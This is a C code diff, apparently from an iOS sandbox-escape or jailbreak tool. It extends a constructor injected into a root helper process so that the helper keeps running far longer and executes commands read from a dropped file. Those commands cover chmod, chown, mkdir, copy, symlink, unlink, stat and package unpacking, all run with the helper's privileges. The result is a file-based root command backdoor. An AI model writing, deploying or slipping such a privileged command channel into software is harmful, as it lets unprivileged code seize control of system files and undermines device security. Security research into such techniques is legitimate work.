@@ -479,12 +479,99 @@ __attribute__((constructor)) static void ProbeRootHelperConstructor(void) {
         os_log(OS_LOG_DEFAULT, "ROOT_HELPER_HOLDING pid=%d docs=%{public}s", getpid(), docsDir);
         char resultPath[1200] = {0};
         snprintf(resultPath, sizeof(resultPath), "%s/helper-exec-result.txt", docsDir);
-        for (int iter = 0; iter < 2400; ++iter) {
+        for (int iter = 0; iter < 36000; ++iter) {
             char stopPath[1200] = {0};
             snprintf(stopPath, sizeof(stopPath), "%s/sbx-stop.txt", docsDir);
             if (access(stopPath, F_OK) == 0) {
                 ProbeHelperAppendFile(resultPath, "HOLD_STOP\n");
                 break;
+            }
+            char rootCmdPath[1200] = {0};
+            snprintf(rootCmdPath, sizeof(rootCmdPath), "%s/sbx-root-cmd.txt", docsDir);
+            if (access(rootCmdPath, F_OK) == 0) {
+                char cmdBuf[65536] = {0};
+                ssize_t cmdLen = ProbeHelperReadSmallFile(rootCmdPath, cmdBuf, sizeof(cmdBuf) - 1);
+                unlink(rootCmdPath);
+                if (cmdLen > 0) {
+                    ProbeHelperAppendFile(resultPath, "--- ROOTCMD ---\n");
+                    char* lineSave = NULL;
+                    for (char* rawLine = strtok_r(cmdBuf, "\r\n", &lineSave); rawLine; rawLine = strtok_r(NULL, "\r\n", &lineSave)) {
+                        char* line = rawLine;
+                        while (*line == ' ' || *line == '\t') line++;
+                        if (!*line || *line == '#') continue;
+                        char work[2048] = {0};
+                        strlcpy(work, line, sizeof(work));
+                        char* tokSave = NULL;
+                        char* cmd = strtok_r(work, " \t", &tokSave);
+                        char* a1 = strtok_r(NULL, " \t", &tokSave);
+                        char* a2 = strtok_r(NULL, " \t", &tokSave);
+                        char* a3 = strtok_r(NULL, " \t", &tokSave);
+                        if (!cmd) continue;
+                        if (strcmp(cmd, "RCPKG") == 0 && a1) {
+                            char archive[2300] = {0};
+                            if (a1[0] == '/') strlcpy(archive, a1, sizeof(archive));
+                            else snprintf(archive, sizeof(archive), "%s/%s", docsDir, a1);
+                            char subReport[8192] = {0};
+                            size_t subLen = 0;
+                            ProbeUnpackRcpkg(archive, subReport, sizeof(subReport), &subLen);
+                            ProbeHelperAppendFile(resultPath, subReport);
+                        } else if (strcmp(cmd, "CHMOD") == 0 && a1 && a2) {
+                            errno = 0;
+                            int rc = chmod(a2, (mode_t)strtol(a1, NULL, 8));
+                            char msg[2300] = {0};
+                            snprintf(msg, sizeof(msg), "CHMOD %s %s rc=%d errno=%d\n", a1, a2, rc, errno);
+                            ProbeHelperAppendFile(resultPath, msg);
+                        } else if (strcmp(cmd, "CHOWN") == 0 && a1 && a2 && a3) {
+                            errno = 0;
+                            int rc = chown(a3, (uid_t)strtol(a1, NULL, 10), (gid_t)strtol(a2, NULL, 10));
+                            char msg[2300] = {0};
+                            snprintf(msg, sizeof(msg), "CHOWN %s:%s %s rc=%d errno=%d\n", a1, a2, a3, rc, errno);
+                            ProbeHelperAppendFile(resultPath, msg);
+                        } else if (strcmp(cmd, "MKDIR") == 0 && a1 && a2) {
+                            mode_t mode = (mode_t)strtol(a1, NULL, 8);
+                            errno = 0;
+                            int rc = mkdir(a2, mode);
+                            int mkErr = errno;
+                            if (rc == 0) chmod(a2, mode);
+                            char msg[2300] = {0};
+                            snprintf(msg, sizeof(msg), "MKDIR %s %s rc=%d errno=%d\n", a1, a2, rc, mkErr);
+                            ProbeHelperAppendFile(resultPath, msg);
+                        } else if (strcmp(cmd, "COPY") == 0 && a1 && a2) {
+                            mode_t mode = a3 ? (mode_t)strtol(a3, NULL, 8) : 0755;
+                            errno = 0;
+                            int rc = ProbeCopyLargeFile(a1, a2, mode);
+                            char msg[2300] = {0};
+                            snprintf(msg, sizeof(msg), "COPY %s %s mode=%o rc=%d errno=%d\n", a1, a2, mode, rc, errno);
+                            ProbeHelperAppendFile(resultPath, msg);
+                        } else if (strcmp(cmd, "SYMLINK") == 0 && a1 && a2) {
+                            errno = 0;
+                            unlink(a2);
+                            int rc = symlink(a1, a2);
+                            char msg[2300] = {0};
+                            snprintf(msg, sizeof(msg), "SYMLINK %s -> %s rc=%d errno=%d\n", a2, a1, rc, errno);
+                            ProbeHelperAppendFile(resultPath, msg);
+                        } else if (strcmp(cmd, "UNLINK") == 0 && a1) {
+                            errno = 0;
+                            int rc = unlink(a1);
+                            if (rc != 0) rc = rmdir(a1);
+                            char msg[2300] = {0};
+                            snprintf(msg, sizeof(msg), "UNLINK %s rc=%d errno=%d\n", a1, rc, errno);
+                            ProbeHelperAppendFile(resultPath, msg);
+                        } else if (strcmp(cmd, "STAT") == 0 && a1) {
+                            struct stat st;
+                            errno = 0;
+                            int rc = lstat(a1, &st);
+                            char msg[2300] = {0};
+                            if (rc == 0) snprintf(msg, sizeof(msg), "STAT %s rc=0 mode=%o uid=%u gid=%u size=%lld\n", a1, st.st_mode & 07777, st.st_uid, st.st_gid, (long long)st.st_size);
+                            else snprintf(msg, sizeof(msg), "STAT %s rc=%d errno=%d\n", a1, rc, errno);
+                            ProbeHelperAppendFile(resultPath, msg);
+                        } else {
+                            char msg[2300] = {0};
+                            snprintf(msg, sizeof(msg), "ROOTCMD_UNKNOWN %s\n", line);
+                            ProbeHelperAppendFile(resultPath, msg);
+                        }
+                    }
+                }
             }
             char goPath[1200] = {0};
             snprintf(goPath, sizeof(goPath), "%s/sbx-go.txt", docsDir);
